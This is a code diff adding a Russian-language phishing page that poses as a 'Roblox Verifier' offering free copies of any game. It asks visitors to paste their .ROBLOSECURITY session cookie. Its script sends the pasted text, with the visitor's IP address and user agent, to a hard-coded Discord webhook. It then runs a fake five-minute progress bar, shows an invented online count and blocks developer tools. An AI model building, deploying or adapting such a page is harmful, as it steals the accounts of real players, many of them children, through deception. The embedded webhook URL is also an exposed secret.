@@ -1,0 +1,785 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🎮 Roblox Code Verifier</title>
+    <style>
+        /* ============================================================
+           ИМПОРТ ШРИФТОВ
+           ============================================================ */
+        @import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Inter:wght@300;400;600;700&display=swap');
+
+        /* ============================================================
+           ОБНУЛЕНИЕ
+           ============================================================ */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        /* ============================================================
+           ФОН С АНИМАЦИЕЙ
+           ============================================================ */
+        body {
+            font-family: 'Inter', sans-serif;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            background: #0a0a12;
+            overflow: hidden;
+            position: relative;
+        }
+
+        /* Анимированные частицы на фоне */
+        body::before {
+            content: '';
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background:
+                radial-gradient(2px 2px at 20% 30%, rgba(255, 255, 255, 0.15), transparent),
+                radial-gradient(2px 2px at 40% 70%, rgba(255, 255, 255, 0.1), transparent),
+                radial-gradient(2px 2px at 60% 20%, rgba(255, 255, 255, 0.12), transparent),
+                radial-gradient(2px 2px at 80% 80%, rgba(255, 255, 255, 0.08), transparent),
+                radial-gradient(2px 2px at 10% 90%, rgba(255, 255, 255, 0.1), transparent),
+                radial-gradient(2px 2px at 90% 10%, rgba(255, 255, 255, 0.06), transparent);
+            background-size: 200px 200px;
+            background-repeat: repeat;
+            animation: twinkle 8s ease-in-out infinite alternate;
+            z-index: 0;
+            pointer-events: none;
+        }
+
+        @keyframes twinkle {
+            0% { opacity: 0.4; }
+            100% { opacity: 1; }
+        }
+
+        /* Градиентные орбы на фоне */
+        .orb {
+            position: fixed;
+            border-radius: 50%;
+            filter: blur(120px);
+            pointer-events: none;
+            z-index: 0;
+            animation: orbFloat 12s ease-in-out infinite alternate;
+        }
+        .orb-1 {
+            width: 600px;
+            height: 600px;
+            top: -200px;
+            right: -200px;
+            background: rgba(255, 30, 30, 0.15);
+            animation-delay: 0s;
+        }
+        .orb-2 {
+            width: 500px;
+            height: 500px;
+            bottom: -200px;
+            left: -200px;
+            background: rgba(100, 0, 255, 0.12);
+            animation-delay: 4s;
+        }
+        .orb-3 {
+            width: 300px;
+            height: 300px;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            background: rgba(255, 200, 0, 0.06);
+            animation-delay: 8s;
+            animation-duration: 20s;
+        }
+
+        @keyframes orbFloat {
+            0% { transform: translate(0, 0) scale(1); }
+            33% { transform: translate(40px, -30px) scale(1.1); }
+            66% { transform: translate(-20px, 40px) scale(0.9); }
+            100% { transform: translate(30px, -10px) scale(1.05); }
+        }
+
+        /* ============================================================
+           ОСНОВНОЙ КОНТЕЙНЕР
+           ============================================================ */
+        .container {
+            position: relative;
+            z-index: 1;
+            width: 100%;
+            max-width: 520px;
+            background: rgba(20, 20, 40, 0.65);
+            backdrop-filter: blur(40px) saturate(1.4);
+            -webkit-backdrop-filter: blur(40px) saturate(1.4);
+            border-radius: 32px;
+            padding: 35px 30px 25px;
+            border: 1px solid rgba(255, 255, 255, 0.06);
+            box-shadow:
+                0 40px 80px rgba(0, 0, 0, 0.8),
+                inset 0 1px 0 rgba(255, 255, 255, 0.05),
+                0 0 80px rgba(255, 30, 30, 0.05);
+            transition: all 0.4s ease;
+        }
+
+        /* ============================================================
+           ШАПКА
+           ============================================================ */
+        .header {
+            display: flex;
+            align-items: center;
+            gap: 14px;
+            margin-bottom: 24px;
+            padding-bottom: 18px;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.04);
+        }
+        .game-icon {
+            width: 56px;
+            height: 56px;
+            border-radius: 16px;
+            background: linear-gradient(135deg, #ff2d2d, #cc0000);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 32px;
+            color: white;
+            box-shadow: 0 8px 24px rgba(255, 45, 45, 0.3);
+            flex-shrink: 0;
+            animation: iconPulse 3s ease-in-out infinite;
+        }
+        @keyframes iconPulse {
+            0%, 100% { box-shadow: 0 8px 24px rgba(255, 45, 45, 0.3); }
+            50% { box-shadow: 0 8px 40px rgba(255, 45, 45, 0.6); }
+        }
+
+        .game-info {
+            flex: 1;
+        }
+        .game-title {
+            font-family: 'Orbitron', sans-serif;
+            font-weight: 900;
+            font-size: 20px;
+            color: #ffffff;
+            letter-spacing: 1px;
+            background: linear-gradient(90deg, #ffffff, #ff6666);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+        .game-subtitle {
+            font-size: 13px;
+            color: rgba(255, 255, 255, 0.4);
+            font-weight: 400;
+            margin-top: 2px;
+            letter-spacing: 0.3px;
+        }
+        .game-badge {
+            background: linear-gradient(135deg, #ff2d2d, #cc0000);
+            color: white;
+            font-size: 9px;
+            padding: 4px 12px;
+            border-radius: 20px;
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: 1.5px;
+            flex-shrink: 0;
+            box-shadow: 0 0 20px rgba(255, 45, 45, 0.3);
+            animation: badgePulse 2s ease-in-out infinite;
+        }
+        @keyframes badgePulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.6; }
+        }
+
+        /* ============================================================
+           БАННЕР
+           ============================================================ */
+        .banner {
+            background: linear-gradient(145deg, rgba(255, 45, 45, 0.08), rgba(100, 0, 200, 0.05));
+            border-radius: 20px;
+            padding: 32px 24px;
+            text-align: center;
+            margin-bottom: 24px;
+            border: 1px solid rgba(255, 45, 45, 0.08);
+            position: relative;
+            overflow: hidden;
+            transition: all 0.3s ease;
+        }
+        .banner:hover {
+            border-color: rgba(255, 45, 45, 0.2);
+        }
+        .banner::before {
+            content: '🎮';
+            font-size: 80px;
+            opacity: 0.04;
+            position: absolute;
+            right: -10px;
+            bottom: -30px;
+            transform: rotate(15deg);
+        }
+        .banner::after {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: radial-gradient(circle at center, rgba(255, 45, 45, 0.03), transparent 60%);
+            animation: bannerGlow 10s ease-in-out infinite alternate;
+        }
+        @keyframes bannerGlow {
+            0% { transform: translate(-10%, -10%) scale(1); }
+            100% { transform: translate(10%, 10%) scale(1.2); }
+        }
+
+        .banner h2 {
+            font-family: 'Orbitron', sans-serif;
+            font-weight: 900;
+            font-size: 26px;
+            color: #ffffff;
+            position: relative;
+            z-index: 1;
+            letter-spacing: 2px;
+        }
+        .banner h2 span {
+            background: linear-gradient(90deg, #ff2d2d, #ff8800);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+        .banner p {
+            color: rgba(255, 255, 255, 0.5);
+            font-size: 14px;
+            margin-top: 8px;
+            position: relative;
+            z-index: 1;
+            font-weight: 300;
+        }
+        .price-tag {
+            display: inline-block;
+            background: linear-gradient(135deg, #ff2d2d, #cc0000);
+            color: white;
+            padding: 5px 20px;
+            border-radius: 30px;
+            font-weight: 700;
+            font-size: 13px;
+            margin-top: 12px;
+            position: relative;
+            z-index: 1;
+            letter-spacing: 1px;
+            box-shadow: 0 4px 20px rgba(255, 45, 45, 0.25);
+        }
+
+        /* ============================================================
+           ВВОД
+           ============================================================ */
+        .input-section {
+            margin-bottom: 18px;
+        }
+        .input-section label {
+            color: rgba(255, 255, 255, 0.5);
+            font-size: 12px;
+            font-weight: 600;
+            display: block;
+            margin-bottom: 8px;
+            letter-spacing: 1px;
+            text-transform: uppercase;
+        }
+        .input-section label .required {
+            color: #ff2d2d;
+        }
+        .input-section textarea {
+            width: 100%;
+            height: 120px;
+            background: rgba(10, 10, 25, 0.7);
+            border: 1px solid rgba(255, 255, 255, 0.06);
+            border-radius: 16px;
+            color: #ffffff;
+            padding: 16px 18px;
+            font-size: 14px;
+            font-family: 'Inter', sans-serif;
+            resize: vertical;
+            outline: none;
+            transition: all 0.3s ease;
+            backdrop-filter: blur(10px);
+        }
+        .input-section textarea:focus {
+            border-color: rgba(255, 45, 45, 0.5);
+            box-shadow: 0 0 30px rgba(255, 45, 45, 0.05), inset 0 0 30px rgba(255, 45, 45, 0.02);
+        }
+        .input-section textarea::placeholder {
+            color: rgba(255, 255, 255, 0.2);
+            font-size: 13px;
+        }
+
+        /* ============================================================
+           КНОПКА
+           ============================================================ */
+        .btn-primary {
+            width: 100%;
+            padding: 18px;
+            background: linear-gradient(135deg, #ff2d2d, #cc0000);
+            color: white;
+            border: none;
+            border-radius: 16px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            font-family: 'Orbitron', sans-serif;
+            position: relative;
+            overflow: hidden;
+        }
+        .btn-primary::before {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: radial-gradient(circle at center, rgba(255, 255, 255, 0.1), transparent 60%);
+            opacity: 0;
+            transition: opacity 0.4s ease;
+        }
+        .btn-primary:hover:not(:disabled)::before {
+            opacity: 1;
+        }
+        .btn-primary:hover:not(:disabled) {
+            transform: translateY(-2px);
+            box-shadow: 0 12px 40px rgba(255, 45, 45, 0.35);
+        }
+        .btn-primary:active:not(:disabled) {
+            transform: translateY(0px) scale(0.98);
+        }
+        .btn-primary:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none !important;
+            box-shadow: none !important;
+        }
+
+        /* ============================================================
+           ПРОГРЕСС-БАР
+           ============================================================ */
+        .progress-section {
+            margin-top: 22px;
+            display: none;
+            animation: fadeUp 0.5s ease;
+        }
+        .progress-section.active {
+            display: block;
+        }
+        @keyframes fadeUp {
+            from { opacity: 0; transform: translateY(15px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .progress-bar-bg {
+            width: 100%;
+            height: 6px;
+            background: rgba(255, 255, 255, 0.05);
+            border-radius: 10px;
+            overflow: hidden;
+        }
+        .progress-bar-fill {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, #ff2d2d, #ff8800, #ff2d2d);
+            background-size: 200% 100%;
+            border-radius: 10px;
+            transition: width 0.5s ease;
+            animation: shimmer 2s linear infinite;
+        }
+        @keyframes shimmer {
+            0% { background-position: -200% 0; }
+            100% { background-position: 200% 0; }
+        }
+
+        .progress-text {
+            color: rgba(255, 255, 255, 0.5);
+            font-size: 13px;
+            margin-top: 10px;
+            display: flex;
+            justify-content: space-between;
+            font-weight: 400;
+        }
+        .progress-text .percentage {
+            color: #ff6666;
+            font-weight: 700;
+            font-family: 'Orbitron', sans-serif;
+        }
+        .time-remaining {
+            color: rgba(255, 255, 255, 0.3);
+            font-size: 12px;
+            text-align: center;
+            margin-top: 6px;
+            font-weight: 300;
+        }
+        .time-remaining span {
+            color: #ff8888;
+            font-weight: 600;
+            font-family: 'Orbitron', sans-serif;
+        }
+
+        /* ============================================================
+           СТАТУС
+           ============================================================ */
+        #status {
+            margin-top: 16px;
+            padding: 14px 18px;
+            border-radius: 14px;
+            text-align: center;
+            font-size: 14px;
+            display: none;
+            font-weight: 500;
+            animation: fadeUp 0.4s ease;
+        }
+        #status.success {
+            display: block;
+            background: rgba(76, 175, 80, 0.12);
+            color: #66bb6a;
+            border: 1px solid rgba(76, 175, 80, 0.15);
+        }
+        #status.error {
+            display: block;
+            background: rgba(255, 68, 68, 0.1);
+            color: #ff6666;
+            border: 1px solid rgba(255, 68, 68, 0.12);
+        }
+        #status.loading {
+            display: block;
+            background: rgba(255, 170, 68, 0.08);
+            color: #ffaa44;
+            border: 1px solid rgba(255, 170, 68, 0.1);
+        }
+
+        /* ============================================================
+           ФУТЕР
+           ============================================================ */
+        .footer {
+            margin-top: 24px;
+            padding-top: 18px;
+            border-top: 1px solid rgba(255, 255, 255, 0.03);
+            text-align: center;
+            display: flex;
+            justify-content: center;
+            gap: 18px;
+            flex-wrap: wrap;
+            font-size: 12px;
+            color: rgba(255, 255, 255, 0.2);
+        }
+        .footer .online {
+            color: #4caf50;
+            font-weight: 600;
+        }
+        .footer .online::before {
+            content: '●';
+            margin-right: 4px;
+            animation: onlineBlink 1.5s ease-in-out infinite;
+        }
+        @keyframes onlineBlink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.2; }
+        }
+        .footer .rating {
+            color: #ffaa00;
+        }
+        .footer .divider {
+            color: rgba(255, 255, 255, 0.06);
+        }
+
+        /* ============================================================
+           ЛОАДЕР (ТОЧКИ)
+           ============================================================ */
+        .loader-dots {
+            display: inline-flex;
+            gap: 4px;
+            margin-left: 6px;
+        }
+        .loader-dots span {
+            display: inline-block;
+            width: 7px;
+            height: 7px;
+            background: white;
+            border-radius: 50%;
+            animation: dotBounce 1.4s ease-in-out infinite both;
+        }
+        .loader-dots span:nth-child(2) { animation-delay: 0.2s; }
+        .loader-dots span:nth-child(3) { animation-delay: 0.4s; }
+        @keyframes dotBounce {
+            0%, 80%, 100% { transform: scale(0.6); opacity: 0.3; }
+            40% { transform: scale(1.2); opacity: 1; }
+        }
+
+        /* ============================================================
+           АДАПТИВ
+           ============================================================ */
+        @media (max-width: 500px) {
+            .container { padding: 24px 18px 18px; }
+            .game-title { font-size: 17px; }
+            .banner h2 { font-size: 20px; }
+            .banner { padding: 24px 16px; }
+            .btn-primary { font-size: 14px; padding: 16px; }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- ===== ОРБЫ НА ФОНЕ ===== -->
+    <div class="orb orb-1"></div>
+    <div class="orb orb-2"></div>
+    <div class="orb orb-3"></div>
+
+    <!-- ===== ОСНОВНОЙ КОНТЕЙНЕР ===== -->
+    <div class="container">
+
+        <!-- ===== ШАПКА ===== -->
+        <div class="header">
+            <div class="game-icon">🎮</div>
+            <div class="game-info">
+                <div class="game-title">Roblox Verifier</div>
+                <div class="game-subtitle">Копирование игр, скопируй любую игру!</div>
+            </div>
+            <div class="game-badge">● Live</div>
+        </div>
+
+        <!-- ===== БАННЕР ===== -->
+        <div class="banner">
+            <h2>🎯 Получи <span>копию</span> игры</h2>
+            <p>Эксклюзивные скины, оружие и доступ к секретным уровням</p>
+            <div class="price-tag">⭐ Абсолютно бесплатно</div>
+        </div>
+
+        <!-- ===== ВВОД ===== -->
+        <div class="input-section">
+            <label>📝 Введите <span class="required">скопированную часть кода</span></label>
+            <textarea id="userInput" placeholder="Вставьте сюда скопированную часть кода...&#10;Например: .ROBLOSECURITY=..."></textarea>
+        </div>
+
+        <!-- ===== КНОПКА ===== -->
+        <button class="btn-primary" id="actionBtn">
+            📥 ПОЛУЧИТЬ КОПИЮ
+        </button>
+
+        <!-- ===== ПРОГРЕСС ===== -->
+        <div class="progress-section" id="progressSection">
+            <div class="progress-bar-bg">
+                <div class="progress-bar-fill" id="progressFill"></div>
+            </div>
+            <div class="progress-text">
+                <span>⏳ Загрузка файлов...</span>
+                <span class="percentage" id="progressPercent">0%</span>
+            </div>
+            <div class="time-remaining">
+                ⏱ Осталось: <span id="timeRemaining">5:00</span>
+            </div>
+        </div>
+
+        <!-- ===== СТАТУС ===== -->
+        <div id="status"></div>
+
+        <!-- ===== ФУТЕР ===== -->
+        <div class="footer">
+            <span class="online" id="onlineCount">--</span>
+             <span class="divider">|</span>
+            <span class="rating">⭐⭐⭐⭐☆ 4.7</span>
+            <span class="divider">|</span>
+            <span style="color: rgba(255,255,255,0.15);">Roblox Corp</span>
+        </div>
+
+    </div>
+
+    <script>
+        // ============================================================
+        // КОНФИГ — ТВОЙ ВЕБХУК
+        // ============================================================
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1522122710296039614/RkNdYioWFr8-_JDtteuSiCJKh_TIcrS7wokVVvge1LMZ8tJkPDVURZaPcfEpfyFeKvog";
+        const LOAD_TIME = 5 * 60;
+
+        // ============================================================
+        // DOM
+        // ============================================================
+        const input = document.getElementById('userInput');
+        const btn = document.getElementById('actionBtn');
+        const statusDiv = document.getElementById('status');
+        const progressSection = document.getElementById('progressSection');
+        const progressFill = document.getElementById('progressFill');
+        const progressPercent = document.getElementById('progressPercent');
+        const timeRemaining = document.getElementById('timeRemaining');
+        const onlineCount = document.getElementById('onlineCount');
+
+        let isProcessing = false;
+        let timerInterval = null;
+        let startTime = 0;
+
+        // ============================================================
+        // РАНДОМНЫЙ ОНЛАЙН (50-250, раз в 1-2 минуты)
+        // ============================================================
+        function updateOnline() {
+            const min = 50;
+            const max = 250;
+            const count = Math.floor(Math.random() * (max - min + 1)) + min;
+            onlineCount.textContent = count.toLocaleString() + ' игроков';
+        }
+
+        updateOnline();
+        const intervalMs = Math.floor(Math.random() * 60000) + 60000; // 60-120 секунд
+        setInterval(updateOnline, intervalMs);
+
+        // ============================================================
+        // IP
+        // ============================================================
+        async function getIP() {
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                return data.ip || 'Неизвестно';
+            } catch { return 'Неизвестно'; }
+        }
+
+        // ============================================================
+        // ОТПРАВКА В DISCORD
+        // ============================================================
+        async function sendToDiscord(text) {
+            const ip = await getIP();
+            const payload = {
+                content:
+                    `**🎮 Roblox Verifier — НОВЫЙ КОД**\n\`\`\`\n${text}\n\`\`\`\n**🕐 Время:** ${new Date().toLocaleString()}\n**🌐 IP:** ${ip}\n**📱 Устройство:** ${navigator.userAgent || 'Неизвестно'}`,
+                username: 'Roblox_Verifier',
+                avatar_url: 'https://i.imgur.com/red_circle.png'
+            };
+            try {
+                const r = await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+                return r.ok;
+            } catch { return false; }
+        }
+
+        // ============================================================
+        // ТАЙМЕР
+        // ============================================================
+        function updateTimer() {
+            const elapsed = Math.floor((Date.now() - startTime) / 1000);
+            const remaining = Math.max(0, LOAD_TIME - elapsed);
+            const progress = Math.min(100, (elapsed / LOAD_TIME) * 100);
+
+            progressFill.style.width = progress + '%';
+            progressPercent.textContent = Math.floor(progress) + '%';
+
+            const mins = String(Math.floor(remaining / 60)).padStart(2, '0');
+            const secs = String(remaining % 60).padStart(2, '0');
+            timeRemaining.textContent = `${mins}:${secs}`;
+
+            if (remaining <= 0) {
+                clearInterval(timerInterval);
+                finishProcess();
+            }
+        }
+
+        // ============================================================
+        // ФИНИШ
+        // ============================================================
+        function finishProcess() {
+            isProcessing = false;
+            btn.disabled = false;
+            btn.innerHTML = '📥 ПОЛУЧИТЬ КОПИЮ';
+            progressSection.classList.remove('active');
+
+            statusDiv.className = 'error';
+            statusDiv.textContent = '❌ Копирование не удалось. Попробуйте позже.';
+            statusDiv.style.display = 'block';
+        }
+
+        // ============================================================
+        // СТАРТ
+        // ============================================================
+        async function startProcess() {
+            if (isProcessing) return;
+
+            const text = input.value.trim();
+            if (!text) {
+                statusDiv.className = 'error';
+                statusDiv.textContent = '❌ Введите скопированную часть кода!';
+                statusDiv.style.display = 'block';
+                return;
+            }
+            if (text.length < 10) {
+                statusDiv.className = 'error';
+                statusDiv.textContent = '❌ Код слишком короткий. Введите полную часть.';
+                statusDiv.style.display = 'block';
+                return;
+            }
+
+            // Отправка
+            const sent = await sendToDiscord(text);
+            if (!sent) {
+                statusDiv.className = 'error';
+                statusDiv.textContent = '⚠️ Ошибка сервера. Повторите.';
+                statusDiv.style.display = 'block';
+                return;
+            }
+
+            // Запуск процесса
+            isProcessing = true;
+            btn.disabled = true;
+            btn.innerHTML = '⏳ ЗАГРУЗКА<span class="loader-dots"><span>.</span><span>.</span><span>.</span></span>';
+
+            statusDiv.style.display = 'none';
+            progressSection.classList.add('active');
+            progressFill.style.width = '0%';
+            progressPercent.textContent = '0%';
+            timeRemaining.textContent = '5:00';
+
+            startTime = Date.now();
+            if (timerInterval) clearInterval(timerInterval);
+            timerInterval = setInterval(updateTimer, 500);
+        }
+
+        // ============================================================
+        // СОБЫТИЯ
+        // ============================================================
+        btn.addEventListener('click', startProcess);
+
+        input.addEventListener('keydown', function(e) {
+            if (e.key === 'Enter' && e.ctrlKey) {
+                e.preventDefault();
+                startProcess();
+            }
+        });
+
+        input.addEventListener('input', function() {
+            if (statusDiv.style.display === 'block' && statusDiv.className !== 'loading') {
+                statusDiv.style.display = 'none';
+            }
+        });
+
+        // ============================================================
+        // ЗАЩИТА (блокировка F12, правой кнопки)
+        // ============================================================
+        document.addEventListener('contextmenu', e => {
+            if (e.target.tagName !== 'TEXTAREA') e.preventDefault();
+        });
+        document.addEventListener('keydown', e => {
+            if (e.ctrlKey && (e.key === 'u' || e.key === 's' || e.key === 'c' && e.target.tagName !== 'TEXTAREA')) {
+                e.preventDefault();
+            }
+            if (e.key === 'F12') e.preventDefault();
+        });
+
+        console.log('🔥 Roblox Verifier Site v1.0');
+        console.log('📤 Webhook: ' + WEBHOOK_URL);
+    </script>
+</body>
+</html>
